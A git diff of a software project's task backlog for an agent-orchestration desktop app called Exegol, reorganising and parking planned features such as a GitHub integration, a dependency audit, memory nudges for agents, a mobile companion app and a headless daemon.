+- Assistants with a purpose as complements of the Commander (a session with a written purpose and a schedule), not a second hierarchy
+- Schedules with an interface (the engine exists, `main/scheduler/`): for the Commander first, to review repos or assign recurring work
+- A watcher of what is deployed: site up, console and network errors, a score, a report in the inbox for the developer to assign or not; read-only enforced by Exegol
+- Outside agents (review bots, other teams) reporting to Exegol: GitHub comments over PR watch as the recommended channel; open whether every report has a repo behind it
+- Secrets per project, encrypted, and how a value reaches a session
+- From TaroBird: the follow-up queue's missing parts (reorder, edit, survive a quit, show in the chats) and Commander tickets, which wait on "direct" in T224
+- Left out for now: Gmail and Calendar in Exegol
+- (was T133, merged 2026-12-01, `added: 2026-07-04`) A remote notification channel, Telegram
+  first: the same `deliver()` interface as the NotificationBus, an allowlist of chat ids, replies
+  through the answer-agent-questions path (T200.6)
 
 ---
 
-### T169 — Worktree coordination model (coordinator + workers) `added: 2026-08-13`
-**Priority**: P2 | **Effort**: M | **Source**: Antonio's working pattern, 2026-08-13
+## Integrations and dependencies (Wave 2, competitive review 2026-07)
 
-Two shapes, both real, and messaging should serve each:
-- **One repo, one folder**: the coordinator (e.g. Juanito) holds the main checkout; helpers
-  get their own temporary worktrees so parallel edits don't collide, and hand work back as
-  commits/PRs the coordinator reviews. Needs: spawn-with-worktree from a link/room, and the
-  coordinator being told the branch/PR to review.
-- **Front + back (separate folders)**: no worktree needed — the folders already isolate.
-  The coordinator's value is sequencing and review, not conflict avoidance. This is the
-  cross-project case, so the origin line in the message header matters.
-
-Depends on the T162 link roles (reviewer/feedback) and pairs with T166's per-agent MCP
-identity, which is what makes several agents in one cwd viable at all.
-
----
-
-### T158 — Memory Habit Protocol `added: 2026-08-11`
-**Priority**: P1-P2 (small, high-leverage — natural follow-up to the verified MCP loop) | **Effort**: S-M | **Source**: Antonio's question ("que el agente recuerde usar la memoria solo") + `RESEARCH/ENGRAM_2026_08.md` (5-layer habit stack) + `RESEARCH/TRINITY_2026_08.md` (platform_prompt_service: composed runtime-aware protocol-teacher block per spawn — production reference)
-
-**Why**
-- The MCP memory loop works (verified 2026-08-11) but agents only use it when told.
-  engram proves the fix is environmental: saturate the session with triggers, nudges and
-  contracts — no auto-capture, the model does every save, but it never forgets to.
-
-**Scope (adapted to Exegol's architecture — main-process logic, no bash hooks)**
-1. **MCP server instructions**: add the PROACTIVE SAVE RULE + search-first triggers to our
-   server's instruction surface (shim initialize response / tool descriptions)
-2. **Spawn-context protocol block**: trigger list ("user confirms/rejects an approach →
-   memory_save"), self-check line, "memory_list at task start", session-summary-before-done
-   — appended to the existing memory injection in `buildSpawnContext`
-3. **Declarative per-provider instruction registry** (engram agents.go model): canonical
-   protocol + per-CLI native rules-file target written as a managed block (reuse T140
-   writer) — covers hook-less CLIs (gemini/agy/opencode/devin)
-4. **Turn-boundary save nudge**: main process tracks last memory_save per agent; if session
-   >5min and no save >15min, inject a one-line reminder at the next Stop signal (T123),
-   15-min cooldown debounce
-5. Memory store upgrades (can split): `topic_key` upsert slots + save-time conflict
-   surfacing with agent-as-judge (`judgment_required` → `memory_judge`, ask-user threshold)
-
-**Likely files**
-- `main/mcp/{exegol-protocol,exegol-tools,exegol-mcp-shim-bin}.ts`, `main/agents/spawn-context.ts`,
-  `main/agents/agent-session-callbacks.ts` (nudge on Stop), `main/knowledge/managed-block.ts`,
-  `main/memory/store.ts` (+migration for topic_key/relations)
-
----
-
-### T58 — Runtime Permission Modes (remaining delta) `added: 2026-04-01`
-**Priority**: P2 | **Effort**: S | **Source**: Anvil
-
-Core shipped in v0.4.3 (types, spawn injection, modal selector, badge, pipeline propagation — archived in `TASK_COMPLETED/2604.md`). Remaining:
-- Runtime mode switching (change mode while agent is running)
-- Scheduler task `accessMode` propagation
-(MCP tool-set gating shipped: `getToolDefsForAccessMode` in the Exegol MCP server; archived 2026-10-04.)
-
-**Likely files**
-- `apps/desktop/src/main/agents/*`
-- `apps/desktop/src/main/pipeline/*`
-- `apps/desktop/src/renderer/components/agents/SpawnAgentModal.tsx`
-- `apps/desktop/src/renderer/components/terminal/*`
-
----
-
-## Post-launch Backlog — Inspired by Competitors
-
-### T93 — Mobile Companion App `added: 2026-04-15`
-**Priority**: P3 | **Effort**: Very large | **Source**: Paseo Expo client
-
-**Why**
-- Long-running agents benefit enormously from remote monitoring: get notified on
-  the phone when an agent enters `waiting_input`, approve/deny, read scrollback.
-  This is Paseo's killer differentiator.
-- Requires T94 (daemon mode) as prerequisite.
-
-**Scope**
-- New Expo/React Native app in `apps/mobile/`
-- Connects to daemon via WebSocket + auth token (QR code pairing)
-- v1: read-only — list agents, status, read ring buffer, push notifications
-- v1.1: approve waiting_input, send one-line prompts, kill agents
-- v2: full terminal view via a terminal emulator library
-
-**Likely files**
-- New: `apps/mobile/` (entire new Expo app)
-- `apps/desktop/src/main/daemon/ws-server.ts` (WebSocket transport for mobile)
-- `apps/desktop/src/main/security/pairing.ts` (QR token exchange)
-
----
-
-### T94 — Headless Daemon Mode `added: 2026-04-15`
-**Priority**: P3 | **Effort**: Large | **Source**: Paseo daemon architecture
-
-**Why**
-- Prerequisite for T93 (mobile) and a valuable standalone feature: run Exegol
-  on a server/VPS and connect from anywhere. Enables CI-style agent pipelines
-  without keeping the desktop app open.
-
-**Scope**
-- Extract the sidecar + DB + agent manager into a standalone daemon that runs
-  without Electron (pure Node)
-- Expose the existing tRPC router over WebSocket in addition to IPC
-- Auth: token-based, stored in OS keychain for desktop client, in user file for
-  mobile/CLI
-- Desktop app becomes "a thin client to the daemon" by default, can still run
-  embedded daemon for local use
-- CLI (T89) also benefits from remote connection mode
-- From T188 (moved 2026-10-04): the MCP server ships in the build and runs as a **headless daemon**
-  (`exegol watch`, launchd), shared with the Owl / council tools; the Electron window is a view,
-  not the runtime
-
-**Likely files**
-- New: `apps/daemon/` (standalone daemon bundle)
-- `apps/desktop/src/main/ipc/router.ts` (WebSocket transport)
-- `apps/desktop/src/main/security/keystore.ts` (daemon tokens)
-- `packages/shared/src/transport/*` (shared ws protocol)
-
----
-
-## Wave 2 Backlog — Competitive Review 2026-07
-
-> Source analysis: `docs/RESEARCH/COMPETITIVE_REVIEW_2026_07.md`. Repos studied were cloned locally
-> (not part of this repo).
-
-
----
-
+> Source analysis: `docs/RESEARCH/COMPETITIVE_REVIEW_2026_07.md`.
 
 ### T142 — Integrations Hub: GitHub API first `added: 2026-07-04`
 **Priority**: P1 | **Effort**: M | **Source**: original idea (Antonio) + emdash (11 tracker integrations validate demand); extends T71 · **reference implementation study: `RESEARCH/TERRAGON_OSS_2026_07.md`** (github_pr snapshot schema, pure derivation helpers, dirty-check→push refresh, review-comment→fix-agent prompt recipe, one-agent-per-PR debounce, one-line "Fix CI", PR idempotency — plus what NOT to copy: webhooks/App auth; poll with `gh` token + ETag/GraphQL instead)
@@ -1397,12 +1491,17 @@ Core shipped in v0.4.3 (types, spawn injection, modal selector, badge, pipeline 
     8-35 s)
   - ~~Orphans~~ done 2026-10-08 (`chore/post-build-cleanup`): daily in-app sweep of rows with a
     missing folder, archived-over-a-day worktrees and row-less folders under the RELEASE.md rule
-    (async delete); `clean:build` handles `.claude/worktrees/agent-*` whose PR merged or closed. Left:
-    remove on PR merge while the app runs, the size warning, and moving the agent-exit cleanup off
-    the synchronous git2 remove
+    (async delete); `clean:build` handles `.claude/worktrees/agent-*` whose PR merged or closed. The
+    daily janitor (`system/worktree-janitor.ts`) frees `node_modules` and build output of worktrees
+    idle for a day, and worktree work is saved before cleanup (`agents/worktree-save.ts`). Removal
+    on PR merge while the app runs and the background delete on agent exit: done 2026-12-04
+    (`TASK_COMPLETED/2612.md`), and the size warning with "Clean the safe ones" the same day
 - (T174, worktree hygiene) **Symlinked shared directories across worktrees** (one `node_modules`
   serves all) and background worktree deletion: removing a `node_modules` tree synchronously
   blocked Orca's IPC 8-35s
+
+- Decide: should agents get the saved GitHub token as `GH_TOKEN`? Today only Exegol's own `gh` calls use it (`ghEnv`, `integrations/github/gh.ts`); an agent's `gh` uses the person's login
+- (was T216, moved 2026-12-01) One `gh api graphql` query per poll instead of two `gh` processes per repo
 
 **Likely files**
 - New: `apps/desktop/src/main/integrations/*`, migration (pr_links table)
@@ -1410,17 +1509,16 @@ Core shipped in v0.4.3 (types, spawn injection, modal selector, badge, pipeline 
 
 ---
 
-
 ### T144 — Dependency & Library Audit `added: 2026-07-04`
 **Priority**: P2 | **Effort**: S-M | **Source**: internal
 
 **Scope**
-- Upgrade pass: Electron 41 → current stable, React 18 → 19 (evaluate: emdash ships 19), xterm/addons, node-pty rebuild chain, Biome, TS
+- Upgrade pass: Electron 41 → current stable (41 gets no more fixes: 8 advisories, one high about certificates, are fixed only from 42.11.16 on, checked 2026-12-30), streamdown 2.8 (entry chunk +370 kB, Mermaid through a plugin), Monaco 0.55 → 0.58 (0.55 carries DOMPurify 3.2.7 inside, 23 advisories, one high; 0.58 pins 3.4.17), React 18 → 19 (evaluate: emdash ships 19), xterm/addons, node-pty rebuild chain, Biome, TS
 - `spark audit` + `bun pm ls` review: prune unused deps, dedupe, license check pre-open-source
 - **knip**: pruned 2026-09-29 (unused exports 66 → 5, knip findings 90 → 8). No knip config is committed: decide between committing it with a `bun run knip` script, or dropping it.
-- Bundle budget: initial chunk ≤ 1MB enforced in CI (fonts already lazy — verify), track in BENCHMARKS.md
+- Entry chunk to 1 MB (1,518 kB on 2026-12-30, CI fails when it and its preloads pass 2,300): what is left is Exegol's own code, so the next step is lazy Dashboard modes and dialogs; fonts already lazy, verify
 - Rust: `cargo update` + clippy pedantic re-run; napi + memchr versions
-- Baseline 2026-07 was 0 files >450 LOC. 2026-09-22: 8 files >500 LOC (`SpawnAgentModal.tsx` 689, `exegol-server.ts` 626, `AgentDashboard.tsx` 612, `migrations.ts` 590, `procedures/agents.ts` 570, `FileExplorer.tsx` 514, `WorkspacePane.tsx` 507, `exegol-mcp-config.ts` 506)
+- File size: no source file over 500 LOC since the 2026-11-25 splits (`TASK_COMPLETED/2611.md`, "Size limit"; largest 497, `system/resources.ts`)
 - Dead surface inventory 2026-09-22: see T185.4
 - **MCP HOST** (moved here from the Wave 2 verification list on 2026-10-04): Exegol connecting to
   external servers (`mcp/host.ts`, `registry.ts`, the `mcp.*` connect/tools procedures), kept on
@@ -1431,122 +1529,9 @@ Core shipped in v0.4.3 (types, spawn injection, modal selector, badge, pipeline 
   (agents cannot call tools outside their own MCP config). Rebuild on `@modelcontextprotocol/sdk`
   when there is a real consumer (e.g. a pipeline step calling a tool without an agent).
 - **Orphaned tRPC procedures** (in `preload/capabilities.json`, no caller in `apps/desktop/src`, scan 2026-09-29):
-  - Decided: `scheduler.*` (T185.1, no UI, kept until decided); `indexer.*` and `search.*` (T185.2, kept on purpose); `mcp.*` host procedures (MCP HOST note, kept on purpose); `queue.*` (T185.4); `budgets.list/delete` (budgets cannot be deleted from the UI, 2026-09-28 audit); `memory.extract` (T193.8); `messages.conversation` (kept, read-only)
-  - Undecided, wire or delete one by one: `projects.open`, `agents.getStatus/updateStatus/getParallelRun/cancelParallelRun/preflight` (cancel: T185.3), `tokenUsage.history/pipelineRunCost`, `apiKeys.test`, `diff.structuredDiff`, `scrollback.exists`, `oplog.listAgent`, `skills.getContent/getEnabledForSpawn`, `skillInstaller.lockFile`, `memory.getContext/updateRelevance`, `qaTests.get`, `fsSearch.fuzzyFind/grep`, `projectGroups.reorder`
+  - Decided: `scheduler.*` (T185.1, no UI, kept until decided); `indexer.*` and `search.*` (T185.2, kept on purpose); `mcp.*` host procedures (MCP HOST note, kept on purpose); `queue.*` (T185.4); `budgets.list/delete` (budgets cannot be deleted from the UI, 2026-09-28 audit; the fix is in T213); `messages.conversation` (kept, read-only)
+  - Undecided, wire or delete one by one: `projects.open`, `agents.getStatus/updateStatus/getParallelRun/cancelParallelRun/preflight` (cancel: T185.3), `tokenUsage.history/pipelineRunCost`, `apiKeys.test`, `diff.structuredDiff`, `scrollback.exists`, `oplog.listAgent`, `skills.getContent/getEnabledForSpawn`, `skillInstaller.lockFile`, `qaTests.get`, `fsSearch.fuzzyFind/grep`, `projectGroups.reorder`
 - ~~Recovery half-wiring~~ resolved 2026-07: `invalidatePane`/`getRecoveryToken`/`RecoveryToken` removed (`invalidReason` stays — set via `updatePane`, rendered in WorkspacePane); unused deps removed (`@radix-ui/react-dialog` in desktop+ui, `react-dropdown-menu` + `lucide-react` in ui)
-
----
-
-
-
-### T133 — Remote Notification Channel (Telegram first) `added: 2026-07-04`
-**Priority**: P2 | **Effort**: M | **Depends**: T124
-- Telegram bot channel implementing the same `deliver()` interface; allowlist of chat ids; optional reply→prompt injection later. Validated demand: Orca mobile app, AgentsRoom.
-- Depends on T200.6 (answer agent questions): the remote channel replies through the same path.
-- Why (from the old P2 bets list): remote continuity is the most visible gap vs Omnara / Claude web
-  / Codex Remote.
-
-### T134 — ACP Boundary (experimental) `added: 2026-07-04`
-**Priority**: P2 | **Effort**: L | **Source**: emdash `packages/core/src/acp/`, t3code `effect-acp`, Zed ACP
-- Agent Client Protocol (JSON-RPC/stdio) for one provider (Claude Code or Gemini) in an experimental pane; structured events instead of PTY scraping; PTY remains default. Evaluate before committing to boundary refactor.
-> Merged from the `COMPETITIVE_UPDATE_2026_10.md` P2 "headless structured runs" and T189's
-> structured executions on 2026-10-04 (one structured-runs umbrella).
-- (P2) Headless structured runs for pipeline steps and the evaluator: non-interactive steps use the
-  JSON path, not scrollback (monocode `claudeProtocol.ts`, pullfrog, pi `docs/rpc.md`; see T183.11)
-- (T189) Structured executions: spawn CLIs non-interactively (`claude -p`, `codex exec`, gemini)
-  with a prepared prompt/structure, run headless to completion, deliver the result to the project
-  store. "Define prompt + structure, get result" is what live sessions don't cover
-
-### T135 — Derived Status + CDC change_log `added: 2026-07-04`
-**Priority**: P2 | **Effort**: M | **Source**: ComposioHQ/agent-orchestrator (OBSERVE→UPDATE→DERIVE)
-- Persist only durable facts (`activity_state`, `is_terminated`); derive display status read-time by precedence. `change_log` table (SQLite triggers) with seq watermark → renderer reconnects without gaps. Kills stale-status bug class.
-
-### T136 — Tiered Merge Resolver `added: 2026-07-04`
-**Priority**: P2 | **Effort**: M | **Source**: overstory merge queue + clash (worktree conflict detection)
-- For parallel runs/pipelines: (1) clean merge → (2) keep-incoming → (3) AI-resolve → (4) reimplement-from-spec. Auto-commit runtime state files (`.claude/`, etc.) so they never block merges.
-- **Proactive overlap detection**: warn when 2+ active worktrees touch the same files *before* merge time (cheap: compare `git status` paths across worktrees on a timer / on turn end).
-- **Agent-assisted conflict resolution** (merged from the `COMPETITIVE_UPDATE_2026_10.md` P2 on 2026-10-04): ours/theirs/base per hunk + "Resolve with agent" instead of the disabled Resolve (oh-my-pi `conflict://`).
-
-### T137 — Hunk Assignment + Absorb (GitPane) `added: 2026-07-04`
-**Priority**: P2 | **Effort**: M-L | **Source**: GitButler `but-hunk-assignment` + `absorb.rs`
-- Stable hunk UUIDs surviving edits → attribute uncommitted hunks to agents/branches; "absorb" redistributes agent fixups to the right commits.
-
-### T139 — Skills Security Scan (pre-import) `added: 2026-07-04`
-**Priority**: P2 | **Effort**: S-M | **Source**: mission-control Skills Hub scanner
-- Pattern gate before installing external skills/MCP configs: prompt-injection, credential exfil, dangerous shell, obfuscation. Blocks write-to-disk on match; user override with warning.
-
----
-
-
-## Terax Review — Stack Optimizations (Wave 1)
-
-> Source: `docs/RESEARCH/TERAX_STACK_REVIEW.md` (Terax-AI vs Exegol comparison, 2026-05-21).
-> All tasks below cite specific Terax files when copying patterns.
-> Strategic stance: keep AI-spawned CLI as our core; adopt Terax's tighter implementation patterns.
-
-### T122 — Vercel AI SDK + Ollama Support `added: 2026-04-15`
-**Priority**: Wave 1 / P3 (radar) | **Effort**: M | **Source**: Terax `src/modules/ai/lib/agent.ts:70-211` + `transport.ts:71-114`
-
-**Why**
-- Today our direct LLM calls (commit msg `diff-ai.ts:53`, Tier-3 judge `scoring.ts:239`, evaluator, evidence) go through `lib/anthropic.ts#callAnthropicMessage` (withRetry since T150). Still missing: cache breakpoints, provider choice, schema-validated output (regex parse; see T192).
-- Vercel AI SDK v6 gives us all of that + provider-agnostic API. Unlocks **Ollama / LM Studio / local models** via `@ai-sdk/openai-compatible` with a single abstraction.
-- Not vital for our spawned-CLI core — keep on radar but value compounds if we add more in-process LLM utilities.
-
-**Scope**
-- Add deps: `ai`, `@ai-sdk/anthropic`, `@ai-sdk/openai-compatible` (for Ollama/LM Studio).
-- New `apps/desktop/src/main/ai/llm.ts`:
-  - `getAnthropic(db)`: pulls key from `keystore`, returns `LanguageModel`.
-  - `getOllama(baseUrl)`: returns local OpenAI-compatible model.
-  - `applyCacheBreakpoints(messages)`: helper porting Terax's `agent.ts:294-311` pattern.
-- Refactor `diff-ai.ts`:
-  - `generateText({ model, prompt, maxOutputTokens: 120, abortSignal })` instead of fetch.
-- Refactor `scoring.ts:210-280`:
-  - `generateObject({ model, schema: z.object({ clarity: z.number().min(1).max(5), ... }) })` — replaces regex parse on `text.match(/\{[^}]+\}/)`.
-  - Apply cache breakpoints for ~30–50 % cost reduction across Tier-3 evaluations.
-- Settings UI: new "Local Models" section under API Keys for Ollama base URL + model picker.
-- **Anti-pattern reminder**: do NOT add separate code branches for Ollama / LM Studio / MLX. Single OpenAI-compatible abstraction with base-URL + name + key + headers config.
-
-**Likely files**
-- `apps/desktop/package.json`
-- `apps/desktop/src/main/ai/llm.ts` (new)
-- `apps/desktop/src/main/lib/anthropic.ts`, `ipc/procedures/diff-ai.ts`
-- `apps/desktop/src/main/agents/scoring.ts`
-- `apps/desktop/src/renderer/components/settings/ApiKeysSettings.tsx` (Ollama config)
-
----
-
-## Wave 3 candidate — Owl / Fleet Watch `added: 2026-07-28`
-
-> **Definition**: `docs/ARCHITECTURE/OWL_FLEET_WATCH.md` (agreed 2026-07-28). Owl is a
-> NATIVE Exegol feature: background fleet-watch over registered repos, surfacing what
-> Antonio has NOT seen/reviewed (attention tracking), consumed by the UI and by external
-> Claude sessions via the existing MCP layer. Deferred until Wave 2.6 (hardening) closes.
-> Salvage source: the archived `cli-proman` project (maintainer's machine).
-> IDs renumbered 2026-09-22 (were T156/T157/T158/T160, which collided with the dashboard,
-> messaging, memory-habit and alias tasks): T186, T187, T188, T189.
-> 2026-10-04: T186 (Phase 1) and T187 (Phase 2) merged into T153; T159 dropped (its in-process
-> backend contradicted T153's `llama-server` sidecar, the useful parts moved into T153 Phase 2).
-
-### T188 — Owl Phase 3: MCP exposure + digest actions `P2` (depends: T153 Phases 1-2)
-**Scope**: `fleet_digest` / `repo_status` / `mark_seen` tools on `mcp/exegol-server.ts` (the Exegol
-MCP server; was `main/mcp/registry.ts`, which is the unused MCP host);
-digest actions: create task, open session, launch review agent (only Exegol can close this
-loop). External consumer #1: kickoff resume mode reading the digest instead of re-scanning.
-The headless-daemon runtime requirement moved to T94 on 2026-10-04.
-Definition: `docs/ARCHITECTURE/COUNCIL_BASE.md`.
-
-### T189 — Council: cross-family review preset `P2` (depends: T188, T134)
-**Definition**: `docs/ARCHITECTURE/COUNCIL_BASE.md`. Absorbs the standalone "council MCP"
-project: one server, not two. NOT branded "rubber duck".
-Rewritten 2026-10-04: structured executions moved to T134; the bus tools already exist
-(`agent_send`, `message_status`, `messages_check`, `agent_link`, T157/T162) and were dropped.
-**Why**: relay-by-hand between session agents was friction #1 of the jul-2026 conversation audit
-(frontend↔backend, client↔cloud repo pairs).
-**Scope**:
-- Preset: cross-family review of a just-built change (return discrepancies), run as a T134
-  structured execution.
-- Per-project activity view in UI: new threads · council results · owl updates, with the
-  same seen/unseen marks as Owl (one feed, three producers).
 
 ---
 
@@ -1572,3 +1557,18 @@ Rewritten 2026-10-04: structured executions moved to T134; the bus tools already
   (`.exegol/lifecycle.yaml`); left: an `archive` hook on worktree archival and env vars
   (`EXEGOL_ROOT_PATH`, `EXEGOL_WORKTREE_PATH`, `EXEGOL_BRANCH`, `EXEGOL_AGENT_ID`) in
   `lifecycle/loader.ts`. One S change when a hook needs them.
+- **T153 Project Awareness Engine** (`added: 2026-07-04`): built on the memory store, `.exegol/knowledge/`
+  and the Ollama indexer, all retired or without a caller (T217, T226); the Commander now covers
+  part of fleet watch. Rethink after T226. Parked 2026-12-01; spec in `git show a3bdc3b9:docs/TASK_TODO.md`.
+- **T188 Owl Phase 3 and T189 Council** (`added: 2026-07-28`): depend on T153 and T134. Parked 2026-12-01.
+- **T122 Vercel AI SDK + Ollama** (`added: 2026-04-15`): no in-process LLM consumer grew and Ollama has
+  no caller (T226). Parked 2026-12-01.
+- **T93 Mobile companion and T94 headless daemon** (`added: 2026-04-15`): very large; T230 weighs the
+  outside channels first. Parked 2026-12-01. Reference for a later look: Rex (`RESEARCH/REX_2026_12.md`) runs its
+  server on any machine and its Mac and iPhone clients reach it over SSH or Tailscale, the shape of
+  sessions shared between our machines.
+- **T134 ACP and structured runs, T135 derived status + CDC, T136 tiered merge resolver, T137 hunk
+  assignment, T139 skills security scan** (`added: 2026-07-04`): pipelines and parallel runs have 0
+  rows (T213 audit) and the Skills switch has no effect yet. Parked 2026-12-01; specs in `git show a3bdc3b9:docs/TASK_TODO.md`.
+- **T58 Runtime permission modes, remaining delta** (`added: 2026-04-01`): runtime mode switch and
+  the scheduler's `accessMode`; the scheduler has no UI. Parked 2026-12-01.
